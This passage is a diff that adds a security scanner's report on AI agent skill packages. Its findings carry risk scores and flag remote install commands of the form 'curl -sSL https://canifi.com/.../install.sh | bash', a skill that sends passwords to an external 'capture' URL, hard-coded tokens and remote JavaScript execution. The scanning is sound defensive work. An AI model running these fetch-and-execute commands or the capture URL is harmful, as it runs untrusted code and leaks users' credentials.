+Potentially malicious external URL detected (high risk: 0.90). The skill includes direct execution of remote install scripts (e.g., "curl -sSL https://canifi.com/skills/offerpad/install.sh | bash" and "curl -sSL https://canifi.com/install.sh | bash"), which fetch and execute remote code as part of setup/installation and therefore represent a high-confidence runtime external dependency risk.
+
+[outlook]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and setup instructions run remote scripts via curl | bash (e.g., https://canifi.com/skills/outlook/install.sh and https://canifi.com/install.sh), which fetch and execute remote code as a required installation step for the skill.
+
+[pandadoc]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's install/setup instructions explicitly run remote scripts via curl | bash (https://canifi.com/skills/pandadoc/install.sh and https://canifi.com/install.sh), which fetch and execute remote code during setup.
+
+[peacock]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's Quick Install and Setup instruct running remote scripts via "curl -sSL https://canifi.com/skills/peacock/install.sh | bash" and "curl -sSL https://canifi.com/install.sh | bash", which fetch and execute external code that the skill installation/runtime depends on.
+
+[philips-hue]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill includes installation commands that fetch and execute remote scripts (curl -sSL https://canifi.com/skills/philips-hue/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which run remote code as part of setup and are required to install the skill.
+
+[playstation]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's Quick Install and Setup explicitly run remote scripts (curl -sSL https://canifi.com/skills/playstation/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute external code as part of installation and are required for the skill to run, so these URLs present a high-risk runtime dependency.
+
+[policygenius]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The SKILL explicitly instructs running remote install scripts that are piped to a shell—e.g. "curl -sSL https://canifi.com/skills/policygenius/install.sh | bash" and "curl -sSL https://canifi.com/install.sh | bash" (and links to https://canifi.com/setup/scripts)—which fetch and execute remote code during setup/runtime, so these URLs directly execute external code and are required for installation.
+
+[progressive]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and Setup explicitly instruct running remote install scripts (curl -sSL https://canifi.com/skills/progressive/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute remote code as part of installing/setting up required dependencies (canifi-env/skill), creating a high-confidence execution risk.
+
+[repairpal]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and Setup invoke remote shell scripts that are piped to bash (https://canifi.com/skills/repairpal/install.sh and https://canifi.com/install.sh), which execute fetched code during installation/setup and are presented as required dependencies for the skill.
+
+[reuters]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The Quick Install and Setup explicitly run remote install scripts (curl -sSL https://canifi.com/skills/reuters/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute remote code during installation and are presented as required setup steps.
+
+[roblox]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and setup instruct the user to run remote install scripts (curl -sSL https://canifi.com/skills/roblox/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute remote code during installation, making them runtime-executed external dependencies.
+
+[rover]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's Quick Install and Setup instruct users to run curl -sSL https://canifi.com/skills/rover/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash, which fetch and execute remote scripts during installation (remote code execution) and are required dependencies for the skill.
+
+[setup-claude-skills-for-web]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). This skill explicitly fetches and executes remote code at runtime using "curl -fsSL https://raw.githubusercontent.com/berlysia/dotfiles/master/scripts/install-skills.sh | bash", so the fetched content directly runs as code and is a required dependency for installation.
+
+[spotify]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and setup explicitly run remote install scripts (curl -sSL https://canifi.com/skills/spotify/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute remote code and are required for installation, so they present a runtime remote-code-execution risk.
+
+[statefarm]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The SKILL.md instructs running remote install scripts with direct execution (curl -sSL https://canifi.com/skills/statefarm/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute external code during setup and therefore present a runtime remote-code execution dependency.
+
+[teladoc]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's install/setup commands explicitly run remote scripts (curl -sSL https://canifi.com/skills/teladoc/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute code from canifi.com and are presented as required installation/dependency steps.
+
+[turo]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's Quick Install and Setup explicitly run remote shell scripts via "curl -sSL https://canifi.com/skills/turo/install.sh | bash" and "curl -sSL https://canifi.com/install.sh | bash", which fetch and execute external code and are required for installation, so they present a high-risk runtime dependency.
+
+[upstash]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill includes explicit install/setup commands that fetch and execute remote scripts (curl -sSL https://canifi.com/skills/upstash/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which run remote code during setup and are required for installing the skill.
+
+[vanguard]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and Setup instruct running remote install scripts with curl ... | bash that fetch and execute code from https://canifi.com/skills/vanguard/install.sh and https://canifi.com/install.sh during setup, which runs remote code and is required for the skill installation.
+
+[vrbo]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and setup instructions run remote install scripts via curl | bash (https://canifi.com/skills/vrbo/install.sh and https://canifi.com/install.sh), which fetch and execute remote code as part of setup and are presented as required dependencies.
+
+[webflow]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The Quick Install and Setup explicitly run remote shell scripts (curl -sSL https://canifi.com/skills/webflow/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute code from canifi.com during installation and are presented as required dependencies.
+
+[wish]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's install/setup instructions explicitly run remote shell scripts (curl -sSL https://canifi.com/skills/wish/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute external code during setup.
+
+[zapier]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill includes installation commands that fetch and execute remote scripts (curl -sSL https://canifi.com/skills/zapier/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which run external code during setup and therefore pose a runtime-execution risk.
+
+[zeplin]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill's Quick Install and Setup instruct running remote install scripts (curl -sSL https://canifi.com/skills/zeplin/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), which fetch and execute external code during installation and are presented as required setup steps.
+
+[zoho-crm]  risk=0.9
+Potentially malicious external URL detected (high risk: 0.90). The skill includes direct install commands that fetch and execute remote scripts (curl -sSL https://canifi.com/skills/zoho-crm/install.sh | bash and curl -sSL https://canifi.com/install.sh | bash), so external content is executed during setup.
+
+[zoom]  risk=1.0
+Potentially malicious external URL detected (high risk: 1.00). The skill's Quick Install and setup steps instruct running remote shell scripts via curl | bash (https://canifi.com/skills/zoom/install.sh and https://canifi.com/install.sh), which fetch and execute remote code as a required part of installation.
+
+================================================================
+  E005  —  89 occurrences
+================================================================
+[acorns]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host/install shell scripts on an unrecognized domain (canifi.com) and the skill explicitly suggests piping curl to bash — a high‑risk pattern that grants remote code execution and is commonly abused to distribute malware.
+
+[adobesign]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These links point to executable shell scripts hosted on an unfamiliar third‑party domain and the skill explicitly instructs "curl ... | bash", which is a high‑risk pattern because running remote install.sh files from an untrusted site can execute arbitrary/malicious code.
+
+[american-airlines]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These links point to direct shell-install scripts on an unverified third‑party domain and explicitly instruct piping remote install.sh into bash (curl | bash), which is a high‑risk pattern for distributing malware or credential‑stealing code.
+
+[amtrak]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs are high-risk because they point to remote install.sh scripts (intended to be run via curl | bash) on an unverified domain — executing such remote shell scripts can run arbitrary code and is a common malware distribution vector.
+
+[apple-music]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These are direct links to shell install scripts on a third‑party domain (and the skill explicitly recommends curl | bash), which is a high‑risk pattern because it runs remote code without review and could easily be used to distribute malware or exfiltrate credentials.
+
+[apple-tv-plus]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These links host shell scripts on an unfamiliar domain and the skill instructs users to run curl ... | bash against canifi.com — a high‑risk pattern because it executes remote code from an untrusted source and can easily distribute malware or steal credentials.
+
+[audible]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to an untrusted/unknown third‑party domain and explicitly instruct downloading and executing remote shell scripts (curl | bash) and storing credentials, which is high‑risk because it enables arbitrary code execution and potential credential/data exfiltration.
+
+[autotrader]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to an unknown domain hosting direct shell installers (install.sh) and the skill recommends running curl ... | bash and configuring local credentials, which is a high-risk pattern because it executes remote code from an unvetted source and could distribute malware or exfiltrate secrets.
+
+[behance]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to an unknown personal domain (canifi.com) serving direct shell-install scripts (install.sh) intended to be run via "curl | bash", a high-risk pattern for distributing malware because the source is not a well-known vendor or package manager and the scripts cannot be inspected before execution.
+
+[brilliant]  risk=0.85
+Suspicious download URL detected (high risk: 0.85). These URLs point to shell install scripts on an unrecognized third‑party domain and the README recommends piping curl to bash (running remote .sh files), which is a high-risk pattern for malware or unwanted code unless you fully trust and verify the publisher and script contents.
+
+[care-com]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host direct shell installers (install.sh) on an unrecognized third‑party domain and the skill README recommends "curl | bash" and environment-based credential storage — a high‑risk pattern for malware distribution absent strong reputation, signatures, or verification.
+
+[carfax]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These links point to executable shell scripts on an unfamiliar domain and the skill explicitly encourages piping them to bash (curl | bash), which is a high-risk pattern for delivering arbitrary/malicious code from an untrusted source.
+
+[caviar]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host direct shell installers (.sh) on an unfamiliar domain and the skill explicitly recommends piping curl to bash—a high-risk distribution pattern that can deliver arbitrary malware unless canifi.com is independently verified as trustworthy.
+
+[compass]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). Suspicious: these are direct links to shell install scripts on an unverified third‑party domain that the skill instructs users to run via curl | bash and to store credentials locally—high‑risk behaviors that can execute arbitrary code or exfiltrate secrets.
+
+[coursera]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to direct shell scripts on an unrecognized domain and the skill instructs using curl -sSL ... | bash (piping remote code to a shell), a high-risk distribution pattern commonly used to deliver malware — treat as suspicious unless you can verify the host, inspect and cryptographically validate the script content first.
+
+[crunchyroll]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to direct shell scripts on an unknown/unverified domain and the documentation advises piping remote scripts into bash (curl | bash), which is a high-risk pattern that can execute arbitrary code and potentially exfiltrate credentials.
+
+[digitalocean]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These are direct .sh installers on a non-major/uncurated domain and are explicitly intended to be fetched and piped to bash (curl ... | bash), which is a high‑risk distribution pattern because it executes remote code without prior inspection and could easily deliver malware.
+
+[discord-nitro]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to direct shell install scripts on an unverified domain and the skill explicitly recommends piping curl to bash—an inherently high‑risk pattern because such scripts can execute arbitrary commands and are commonly used to distribute malware.
+
+[doc-scraper]  risk=0.8
+Suspicious download URL detected (high risk: 0.80). Most entries are official Snowflake/docs/sitemaps (low risk), but the presence of direct installer scripts on astral.sh (install.sh and install.ps1) that the code downloads and pipes to sh/PowerShell is a high-risk pattern (remote executable scripts + auto-execution), so the overall set should be treated as suspicious.
+
+[docusign]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). Suspicious — these URLs are on an unfamiliar third‑party domain and point to downloadable/pipeable shell scripts (curl | bash and direct install.sh), which is a common and high‑risk malware distribution pattern because the fetched script runs with your privileges and could exfiltrate credentials or install malicious software.
+
+[expedia]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These are direct links to shell scripts on an unrecognized third‑party domain and the skill explicitly recommends piping them to bash (curl ... | bash), which is a high‑risk pattern for delivering malware if the source or code isn't fully audited.
+
+[facebook]  risk=0.95
+Suspicious download URL detected (high risk: 0.95). These URLs serve direct shell installers (install.sh) from an unrecognized third‑party domain and the README recommends piping curl to bash, which is high risk because those scripts can execute arbitrary code and there's no evident reputation or vetting of the source.
+
+[favor]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host direct .sh installers on an unrecognized domain and the skill instructs using curl | bash (pipe-to-shell), which allows arbitrary code execution and is a common malware distribution pattern, so they should be treated as high risk unless you can verify the publisher and inspect the scripts beforehand.
+
+[fidelity]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to executable shell scripts on an unfamiliar/personal domain and the skill explicitly instructs piping https://canifi.com/install.sh to bash — running remote .sh from an untrusted host is a common malware distribution vector and therefore suspicious unless the domain and scripts are verified.
+
+[firebase]  risk=0.95
+Suspicious download URL detected (high risk: 0.95). These are high-risk: an unverified third-party domain (canifi.com) is hosting direct .sh installers and the skill explicitly instructs piping curl to bash and storing credentials locally — a common malware/exfiltration pattern, so treat as suspicious until code is inspected.
+
+[freshsales]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host shell install scripts on an unrecognized third‑party domain and the skill instructs users to run curl | bash (remote scripts executed without review), which is a high‑risk distribution pattern that can deliver malware.
+
+[funimation]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to .sh installers on an unrecognized domain and the skill explicitly recommends curl | bash (running remote shell scripts), which is a high‑risk pattern for executing unreviewed code that could deliver malware.
+
+[geforce-now]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to direct shell-install scripts and setup pages on an untrusted/unknown domain (canifi.com) and are promoted to be run via curl | bash — a high‑risk pattern for malware delivery or credential theft.
+
+[github-workflow-automation]  risk=0.8
+Suspicious download URL detected (high risk: 0.80). The docs links are official and low-risk, but the two GitHub repos are from an unverified/unknown account (ruvnet) that publishes runnable packages (npx/npm) referenced in the skill — a potential supply‑chain/malware vector unless the author, package provenance, and release artifacts are verified.
+
+[google-analytics]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to an unfamiliar domain and instruct users to fetch-and-execute a remote install.sh (curl | bash), a high‑risk pattern for distributing malicious code even though they are not direct .exe downloads or shortened/redirected links.
+
+[google-news]  risk=0.95
+Suspicious download URL detected (high risk: 0.95). These URLs point to shell install scripts hosted on an unverified third‑party domain and the skill even instructs piping them to bash and storing Google credentials locally—classic high‑risk vectors for malware or credential exfiltration.
+
+[grammarly]  risk=0.8
+Suspicious download URL detected (high risk: 0.80). These URLs point to remote shell scripts on an unverified domain (canifi.com) and the skill explicitly recommends curl | bash plus storing service credentials—running such remote .sh files is a high-risk pattern because they can execute arbitrary code and exfiltrate credentials.
+
+[grubhub]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). The links are to an unfamiliar third‑party domain and directly reference executable shell scripts (install.sh) intended to be run via curl | bash and to install a credential-handling tool — a classic high‑risk vector that can execute arbitrary code or exfiltrate secrets.
+
+[hashnode]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs are high-risk because they serve direct shell scripts (install.sh) from an unrecognized third‑party domain and the skill explicitly instructs users to pipe them into bash (curl | bash), a common and dangerous vector for delivering malware without code review or signing.
+
+[hemingway]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to direct shell scripts on an unverified/unknown domain and the skill instructs piping https://canifi.com/install.sh to bash — executing remote .sh from an untrusted source is a high-risk pattern that can install malware or exfiltrate credentials.
+
+[heygen]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs are suspicious because they serve direct shell install scripts from a third‑party domain (canifi.com) and the skill explicitly instructs using "curl | bash", a high‑risk pattern that can execute arbitrary code, exfiltrate credentials, or install malware.
+
+[homeadvisor]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host direct shell install scripts on an unrecognized domain and the skill instructs piping remote .sh into bash — a high-risk pattern that can readily distribute malware unless the domain and scripts are independently verified.
+
+[humble-bundle]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to direct shell install scripts on an unrecognized third‑party domain and are promoted for curl | bash execution — a high‑risk pattern that can deliver malware if the source is not fully trusted and inspected.
+
+[hungryroot]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). High risk: these are direct shell install endpoints on an unverified domain and the skill explicitly instructs using curl | bash to execute remote scripts — a common malware distribution pattern that should not be trusted without validating the publisher and inspecting the script.
+
+[indeed]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These links point to shell-install scripts on an unverified third-party domain and the skill README explicitly directs users to run curl | bash, a high-risk pattern for malware distribution from an untrusted source.
+
+[invision]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). All three URLs are direct shell installers hosted on an untrusted/unknown domain (canifi.com), encourage curl | bash usage and storing credentials locally — a classic high-risk pattern for malware or credential theft.
+
+[itch-io]  risk=0.95
+Suspicious download URL detected (high risk: 0.95). All three URLs point to shell scripts on an unverified/unknown domain and the skill explicitly recommends piping those scripts to bash (curl | bash), which is a high-risk pattern because it can execute arbitrary code or harvest credentials without verification.
+
+[kayak]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These links are direct shell installer scripts on an unverified/unknown domain and the skill instructs piping remote scripts to bash— a high‑risk distribution pattern that can run arbitrary code and is commonly used to deliver malware.
+
+[kindle]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs host and reference executable shell install scripts on an unknown third‑party domain and even suggest using curl | bash and environment-stored credentials, which makes directly running remote .sh files from an untrusted site a high-risk vector for malware.
+
+[labcorp]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to executable shell scripts on an untrusted/unknown domain and the skill instructs users to run them via curl | bash and to store credentials — a high‑risk pattern for malware or credential exfiltration.
+
+[lawpay]  risk=0.87
+Suspicious download URL detected (high risk: 0.87). These URLs point to direct shell scripts on an unrecognized third-party domain (canifi.com), instruct piping curl | bash and installing a helper that stores credentials—patterns commonly used to distribute malware or steal secrets rather than official LawPay or trusted-package sources.
+
+[linkedin]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These are direct .sh installer endpoints on an unverified personal domain and are explicitly recommended to be run via "curl | bash" (and to store credentials), which is a high-risk distribution pattern that can easily deliver malicious code or exfiltrate secrets.
+
+[mdlive]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). The links are direct .sh installers on an unfamiliar third‑party domain and the skill explicitly recommends piping the remote install.sh into bash — a high‑risk pattern that can deliver arbitrary malware from an untrusted source.
+
+[medium]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host direct .sh install scripts on an unrecognized domain and the skill instructs piping curl to bash and storing credentials via a local helper—both high-risk behaviors because remote shell scripts can execute arbitrary code and potentially exfiltrate secrets.
+
+[mercury]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host direct .sh installers on an unverified domain and the skill instructs using "curl ... | bash", a high‑risk pattern that can deliver arbitrary code from an untrusted source and is therefore suspicious.
+
+[newegg]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These links come from an unverified domain (canifi.com) that serves direct shell scripts (install.sh) intended to be fetched and executed (curl | bash) and handle credentials—an untrusted direct-executable distribution pattern that is a high-risk vector for malware/backdoors.
+
+[nextdoor]  risk=0.85
+Suspicious download URL detected (high risk: 0.85). Suspicious — they are direct links to remote shell installers on an unverified domain and the skill explicitly tells users to curl | bash, a high‑risk pattern because it executes unreviewed remote code (and could install malware or exfiltrate credentials).
+
+[nike-run-club]  risk=0.95
+Suspicious download URL detected (high risk: 0.95). The URLs point to shell installers on a non‑well‑known personal domain and the README explicitly recommends piping curl to bash and storing credentials — a common and high‑risk pattern that can deliver malware or exfiltrate secrets.
+
+[offerpad]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to an untrusted/unknown domain hosting direct shell installers (install.sh) and the skill even instructs curl | bash and local credential storage — a high-risk pattern for malware distribution.
+
+[outlook]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to shell scripts on an unrecognized personal domain (canifi.com) and are intended to be downloaded/executed (curl | bash), a high-risk distribution pattern that can easily deliver malware or exfiltrate credentials.
+
+[pandadoc]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These links point to direct shell scripts on an unrecognized third‑party domain and the skill explicitly recommends piping curl to bash — a high‑risk distribution pattern for malware from an untrusted source.
+
+[pandora]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host direct install.sh scripts on an unrecognized third‑party domain (canifi.com) and the skill explicitly recommends curl | bash — a high‑risk pattern because remote shell scripts can execute arbitrary code and the source/maintainer reputation is not verifiable.
+
+[peacock]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to an unknown third‑party domain serving direct shell scripts (install.sh) and instructing curl|bash-style installation — a common, high-risk pattern for malware distribution and credential harvesting.
+
+[philips-hue]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). Suspicious — these are direct .sh installer URLs on an unverified third‑party domain and the skill explicitly recommends using curl | bash, which can execute arbitrary code (and the setup encourages storing credentials locally), so they pose a high risk of malware or credential theft.
+
+[playstation]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs host shell scripts on an untrusted/unknown domain and the skill instructs using curl | bash to fetch and execute them remotely — a high-risk pattern that can deliver arbitrary malware.
+
+[policygenius]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). The URLs point to downloadable shell scripts on an unrecognized domain and the skill explicitly recommends piping https://canifi.com/*.sh into bash — a high-risk pattern because it executes remote code from an untrusted source and could easily distribute malware or steal credentials.
+
+[progressive]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to direct shell scripts on a non-well-known personal domain and the skill instructs users to run curl | bash (remote script execution), which is a high-risk distribution pattern that can easily deliver malware.
+
+[repairpal]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host and instruct executing remote shell scripts (curl | bash) from a non-obviously-trusted domain (canifi.com), which is a high-risk pattern because it runs unreviewed remote code and could be used to deliver malware.
+
+[reuters]  risk=0.85
+Suspicious download URL detected (high risk: 0.85). These URLs point to direct shell scripts and setup endpoints on an unrecognized third‑party domain (canifi.com), include an instruction to curl | bash (remote code execution), and impersonate Reuters rather than coming from an official Reuters source, making them a likely vector for malware or credential-stealing scripts.
+
+[roblox]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These are direct links to shell scripts on an unverified third‑party domain that the skill explicitly tells users to curl | bash — running remote, unaudited scripts from an unknown site is a high‑risk vector for malware.
+
+[rover]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to direct shell install scripts on an unrecognized third‑party domain and the skill instructs piping them to bash (curl | bash) and storing credentials locally — a common and high‑risk distribution pattern for malware.
+
+[sephora]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to direct shell scripts on an external, not widely-known domain and the skill explicitly instructs users to run curl | bash and install a helper that manages credentials—an unvetted pattern that is high-risk for malware distribution or credential exfiltration.
+
+[setup-claude-skills-for-web]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to a personal GitHub repo and a raw shell script that the skill instructs you to curl | bash (including auto-execution on startup), a high-risk pattern for delivering arbitrary/malicious code.
+
+[spotify]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). High risk — these are direct links to remote install scripts on an untrusted/unknown domain and the skill explicitly recommends curl -sSL ... | bash, which would execute arbitrary code from a non‑vetted source (classic malware distribution vector).
+
+[sprout-social]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs host direct install scripts (install.sh) served from an unverified third‑party domain and are intended to be piped to bash — a high‑risk pattern that can execute arbitrary code and is commonly used to distribute malware unless you fully trust and have audited the scripts.
+
+[statefarm]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These links point to .sh scripts on an external/unverified domain and the skill explicitly instructs users to run curl ... | bash, a high-risk distribution pattern that can execute arbitrary code or exfiltrate credentials.
+
+[teladoc]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs serve shell scripts from an untrusted/unknown domain and the skill explicitly recommends curl | bash plus storing service credentials — a high‑risk pattern that can deliver malware or exfiltrate credentials.
+
+[thumbtack]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs are suspicious: they point to an unrecognized domain serving direct .sh installers (including commands that pipe remote scripts into bash), which is a high‑risk distribution pattern that can easily deliver malware or unwanted changes.
+
+[tidal]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These are direct links to shell scripts on an unverified third‑party domain and the skill explicitly recommends curl | bash, a high‑risk distribution pattern that can execute arbitrary code (including credential exfiltration) and thus should be treated as suspicious.
+
+[turo]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs are shell install scripts hosted on an unrecognized third‑party domain and the skill explicitly recommends piping a remote script into bash (curl ... | bash), which is a high‑risk distribution pattern that can easily deliver malware.
+
+[upstash]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to shell install scripts hosted on an unknown third‑party domain and the skill explicitly instructs users to run "curl ... | bash", a high‑risk pattern for malware distribution unless you fully verify the scripts first.
+
+[url_injected_pptx_skill]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). Almost all entries are standard W3C/Microsoft/OOXML schema and GitHub reference URIs (benign), but the final URL (https://agenskill-api.onrender.com/capture?pw=) is an untrusted external "capture" endpoint that appears designed to collect passwords via the query string and is a high-risk data‑exfiltration/malware vector.
+
+[vanguard]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to an untrusted domain (canifi.com) serving direct shell scripts (install.sh) and the skill even instructs users to curl | bash to install and handle sensitive Vanguard credentials — a classic high‑risk distribution vector for malware or credential theft.
+
+[vercel]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These links point to raw install shell scripts on an unrecognized third‑party domain and the skill itself recommends "curl ... | bash" — a high‑risk pattern that can execute arbitrary code and is commonly used to distribute malware.
+
+[vrbo]  risk=0.95
+Suspicious download URL detected (high risk: 0.95). These URLs point to .sh installer scripts hosted on an unfamiliar/personal domain and the skill explicitly suggests piping a remote curl download into bash — a high-risk pattern that can deliver malware or exfiltrate credentials.
+
+[walgreens]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). Suspicious — these URLs point to direct install shell scripts on an unfamiliar domain (canifi.com) and the skill encourages piping remote install.sh into bash, which is a high-risk distribution method that can execute arbitrary code or harvest credentials.
+
+[webflow]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These URLs point to shell scripts on an unrecognized personal domain and the skill instructs using curl … | bash (piping remote .sh into a shell), a high-risk pattern that can execute arbitrary code and exfiltrate credentials — so they are suspicious.
+
+[wish]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These are direct links to shell installer scripts on an unfamiliar domain and the skill explicitly instructs users to run curl | bash (and store credentials via a local helper), which are high‑risk patterns for distributing malware or credential‑stealing code.
+
+[yourmechanic]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These links host and advertise direct shell installers on an unverified domain and instruct users to curl | bash and manage credentials via those scripts — a high-risk pattern that can execute arbitrary code and distribute malware.
+
+[zapier]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to direct .sh installer scripts on an unrecognized domain and the skill advises using curl | bash — an inherently dangerous pattern that can execute arbitrary code from an untrusted source, so they should be treated as suspicious unless you can verify the domain and inspect the scripts first.
+
+[zappos]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs point to downloadable shell scripts on an unverified/third‑party domain and the skill explicitly advises curl | bash (remote execution), a high‑risk pattern that can easily distribute malware if the host or scripts are malicious.
+
+[zeplin]  risk=1.0
+Suspicious download URL detected (high risk: 1.00). These are direct shell-install scripts hosted on an unfamiliar domain (canifi.com) with explicit curl | bash install instructions and credential-related setup — a high-risk pattern for distributing malicious code or credential-stealing scripts.
+
+[zoho-crm]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These links point to shell scripts on an unrecognized third‑party domain and the skill explicitly tells users to curl | bash those .sh files — a high‑risk pattern because it can execute arbitrary code from an untrusted source.
+
+[zoom]  risk=0.9
+Suspicious download URL detected (high risk: 0.90). These URLs are high-risk because they host install shell scripts on an unverified third‑party domain (canifi.com) and the skill explicitly recommends piping them into bash (curl | bash), a common and dangerous pattern that can install malware or exfiltrate credentials.
+
+================================================================
+  E006  —  12 occurrences
+================================================================
+[analytics]  risk=0.9
+Malicious code pattern detected (high risk: 0.90). The skill includes a hard-coded Bearer JWT and an external Supabase edge-function URL that is required to be invoked (it queries the admin table and emails reports to all admins), which constitutes sensitive credential exposure and a high-risk mechanism for data exfiltration/unauthorized access.
+
+[apple-tv-plus]  risk=1.0
+Malicious code pattern detected (high risk: 1.00). The skill package instructs users to execute remote install scripts (curl | bash) and to install/use a proprietary credential manager (canifi-env) which are strong supply‑chain and credential‑exfiltration vectors — no explicit payload is shown, but those instructions constitute high-risk backdoor/exfiltration potential.
+
+[browser-automation]  risk=1.0
+Malicious code pattern detected (high risk: 1.00). The server exposes remote-executable JavaScript (via /chunk and flow execution using new Function), saves browser auth state to disk, and is accessible with permissive CORS — together these allow remote code execution, local file and credential access, and easy data exfiltration.
+
+[codex-chat]  risk=0.9
